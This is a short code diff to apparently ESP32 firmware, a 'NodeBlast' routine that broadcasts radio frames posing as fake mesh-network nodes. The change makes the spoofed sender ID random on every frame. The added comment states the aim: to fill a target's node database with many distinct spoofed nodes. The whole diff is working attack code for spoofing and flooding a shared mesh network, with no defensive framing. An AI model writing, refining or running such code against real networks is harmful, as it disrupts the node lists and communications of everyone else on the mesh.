@@ -68,7 +68,8 @@ void NodeBlast::applyCmd(const uint8_t *data, size_t len) {
     nameCount_ = 1;
   }
   strlcpy(shortName_, cmd.short_name[0] ? cmd.short_name : "HAX", sizeof(shortName_));
-  baseFrom_ = cmd.from ? cmd.from : (esp_random() | 0x80000000u);
+  randomFrom_ = (cmd.from == 0);  // pinned 'from' => deterministic ids; else random per frame
+  baseFrom_ = cmd.from;
   count_ = cmd.count;
   interval_ = cmd.interval_ms ? (int)cmd.interval_ms : 500;
   keyLen_ = cmd.key.size > sizeof(key_) ? sizeof(key_) : cmd.key.size;
@@ -86,8 +87,12 @@ void NodeBlast::tick() {
   uint32_t now = millis();
   if (now - last_ < (uint32_t)interval_) return;
   last_ = now;
-  // Each name is a distinct spoofed node: id = base + its index.
-  blastOne(names_[nameIdx_], baseFrom_ + nameIdx_);
+  // Pinned base 'from' => stable per-name ids (baseFrom_ + index); otherwise a
+  // fresh random node id every frame, so the target's NodeDB fills with distinct
+  // spoofed nodes rather than one id updated over and over.
+  // high bit set so a random id is never 0 (node-num 0 is invalid -> dropped).
+  uint32_t from = randomFrom_ ? (esp_random() | 0x80000000u) : (baseFrom_ + nameIdx_);
+  blastOne(names_[nameIdx_], from);
   nameIdx_ = (nameIdx_ + 1) % nameCount_;
   if (count_ > 0 && --count_ == 0) active_ = false;
 }
